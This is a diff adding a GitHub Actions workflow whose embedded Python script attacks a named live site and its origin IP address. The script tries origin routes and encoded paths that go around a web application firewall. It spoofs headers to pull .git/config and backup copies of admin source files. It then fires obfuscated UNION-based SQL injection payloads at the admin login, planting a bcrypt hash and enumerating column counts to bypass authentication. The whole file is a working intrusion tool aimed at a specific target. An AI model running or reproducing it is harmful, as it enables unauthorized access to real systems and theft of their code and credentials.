@@ -1,0 +1,87 @@
+name: wafadmin
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - name: WAF bypass for admin source and obfuscated SQLi
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,time
+          urllib3.disable_warnings(); HOST='mining.aipopo.click'; BASE='https://'+HOST; H={'User-Agent':'Mozilla/5.0'}
+          s=requests.Session(); s.headers.update(H); s.verify=False
+
+          print('=== ORIGIN / PORT ROUTES ===',flush=True)
+          tests=[
+            ('http-origin', 'http://134.122.128.29', {'Host':'mining.aipopo.click'}),
+            ('http-domain', 'http://mining.aipopo.click', {}),
+            ('https-origin', 'https://134.122.128.29', {'Host':'mining.aipopo.click'}),
+            ('https-domain', 'https://mining.aipopo.click', {}),
+            ('http-888', 'http://134.122.128.29:888', {'Host':'mining.aipopo.click'}),
+            ('https-8443', 'https://134.122.128.29:8443', {'Host':'mining.aipopo.click'}),
+          ]
+          for tag,root,extra in tests:
+            for p in ['/admin/login.php','/admin/users.php','/admin/login.php.bak','/admin/login.php~','/.git/config']:
+              try:
+                r=requests.get(root+p,headers={**H,**extra},timeout=8,verify=False,allow_redirects=False)
+                print('ORIGIN',tag,p,r.status_code,len(r.content),r.headers.get('location'),r.headers.get('server'),repr(r.text[:220]),flush=True)
+              except Exception as e: print('ORIGINERR',tag,p,repr(e),flush=True)
+
+          print('=== PATH / HEADER WAF BYPASS ===',flush=True)
+          control=['/admin/login.php','/admin/users.php']
+          paths=[
+            '/.git/config','/%2egit/config','/.g%69t/config','/%2e%67%69%74/config','/.git%2fconfig','/.git%252fconfig',
+            '/.git//config','//.git//config','/.git/config/','/.git/config?x=1','/.git/config?.css','/.git/config;.css',
+            '/admin/login.php.bak','/admin/login.php%2ebak','/admin/login.php.%62ak','/admin/login.php.BAK','/admin/login.php.Bak',
+            '/admin/login.php~','/admin/login.php%7e','/admin/login.bak','/admin/login.php.save','/admin/login.php.old',
+            '/admin/config.php.bak','/admin/db.php.bak','/backend/config.php.bak','/backend/db.php.bak',
+            '/config.php.bak','/config/database.php.bak','/includes/config.php.bak','/admin/login.php.bak?x=.css',
+            '/admin/login.php.bak;.css','/admin/login.php.bak/.','/admin/login.php.bak%3f.css'
+          ]
+          hdr_cases=[
+            ('plain',{}),('xff127',{'X-Forwarded-For':'127.0.0.1'}),('xreal127',{'X-Real-IP':'127.0.0.1'}),
+            ('client127',{'Client-IP':'127.0.0.1'}),('forwarded',{'Forwarded':'for=127.0.0.1;proto=https'}),
+            ('google',{'User-Agent':'Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)'}),
+            ('baidu',{'User-Agent':'Mozilla/5.0 (compatible; Baiduspider/2.0; +http://www.baidu.com/search/spider.html)'}),
+            ('ajax',{'X-Requested-With':'XMLHttpRequest'}),('origurl',{'X-Original-URL':'/admin/login.php'}),
+          ]
+          for p in paths:
+            for name,extra in hdr_cases:
+              try:
+                r=requests.get(BASE+p,headers={**H,**extra},timeout=8,verify=False,allow_redirects=False)
+                if r.status_code not in (403,404):
+                  print('PATH_BYPASS',name,p,r.status_code,len(r.content),r.headers.get('content-type'),repr(r.text[:3000]),flush=True)
+              except Exception as e: pass
+
+          print('=== OBFUSCATED SQLI ===',flush=True)
+          h='$2b$10$aGMFhYUpwy09OcKhhyDWi.5bB49AlxmC0HgUSGzoXERUOtLfsDHJO'
+          tests2=[
+            ('lower',"zzz' union select 1,'"+h+"'#",'form'),
+            ('mixed',"zzz' UnIoN SeLeCt 1,'"+h+"'#",'form'),
+            ('version',"zzz'/*!50000UNION*//*!50000SELECT*/1,'"+h+"'#",'form'),
+            ('version-lower',"zzz'/*!50000union*//*!50000select*/1,'"+h+"'#",'form'),
+            ('multipart',"zzz' union select 1,'"+h+"'#",'multipart'),
+            ('multipart-version',"zzz'/*!50000UNION*//*!50000SELECT*/1,'"+h+"'#",'multipart'),
+            ('hexspace',"zzz'%09union%09select%091,'"+h+"'%23",'raw'),
+            ('newline',"zzz'\nunion\nselect\n1,'"+h+"'#",'form'),
+            ('bool_or',"admin'/**/Or/**/True#",'form'),
+          ]
+          def postone(tag,u,kind):
+            try:
+              kw={'headers':H,'timeout':12,'allow_redirects':False,'verify':False}
+              if kind=='form': kw['data']={'username':u,'password':'probe123'}
+              elif kind=='multipart': kw['data']={'username':u,'password':'probe123'}; kw['files']={'x':('x',b'x')}
+              else: kw['data']=('username='+u+'&password=probe123').encode(); kw['headers']={**H,'Content-Type':'application/x-www-form-urlencoded'}
+              r=s.post(BASE+'/admin/login.php',**kw)
+              print('SQ',tag,kind,r.status_code,len(r.content),r.headers.get('location'),s.cookies.get_dict(),repr(r.text[:1600]),flush=True)
+              return r
+            except Exception as e: print('SQERR',tag,kind,repr(e),flush=True)
+          for t,u,k in tests2: postone(t,u,k)
+          # Column counts with MySQL version-comment keyword form.
+          for n in range(2,9):
+            vals=['1']+["'"+h+"'" for _ in range(n-1)]
+            u="zzz'/*!50000UNION*//*!50000SELECT*/"+','.join(vals)+'#'
+            r=postone('cols'+str(n),u,'form')
+            if r is not None and (r.status_code in (301,302) or r.headers.get('location')): break
+          PY
